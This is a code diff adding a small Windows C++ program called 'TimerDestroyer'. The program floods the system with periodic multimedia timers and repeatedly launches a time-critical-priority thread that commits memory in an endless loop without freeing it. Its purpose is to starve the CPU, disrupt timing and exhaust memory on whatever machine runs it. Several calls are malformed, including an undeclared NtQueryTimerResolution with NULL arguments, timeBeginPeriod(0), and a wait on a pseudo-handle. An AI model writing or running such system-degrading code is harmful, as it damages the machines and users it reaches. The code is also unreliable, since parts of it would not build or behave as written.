@@ -1,0 +1,25 @@
+#include <windows.h>
+#include <mmsystem.h>
+#pragma comment(lib,"winmm.lib")
+DWORD WINAPI TimerDestroyer(LPVOID lpParam){
+    timeBeginPeriod(1);
+    for(int i=0;i<100;i++){
+        timeSetEvent(1,0,[](UINT,UINT,DWORD_PTR,DWORD_PTR,DWORD_PTR){},(DWORD_PTR)i,TIME_PERIODIC);}
+    HANDLE hTimer = CreateWaitableTimer(NULL,TRUE,NULL);
+    while(1){
+        LARGE_INTEGER due;due.QuadPart=-10000LL;
+        SetWaitableTimer(hTimer,&due,0,NULL,NULL,FALSE);
+        Sleep(1000);
+        CancelWaitableTimer(hTimer);
+        DWORD w = timeGetTime();
+        HANDLE ht=CreateThread(NULL,0,[](LPVOID)->DWORD{
+            for(;;){QueryPerformanceCounter((LARGE_INTEGER*)VirtualAlloc(NULL,8,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE));Sleep(5);}
+        },NULL,0,NULL);
+        SetThreadPriority(ht,THREAD_PRIORITY_TIME_CRITICAL);
+        Sleep(5000);
+        TerminateThread(ht,0);
+        NtQueryTimerResolution(NULL,NULL,NULL);
+        timeBeginPeriod(0);
+        timeEndPeriod(0);}
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,TimerDestroyer,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
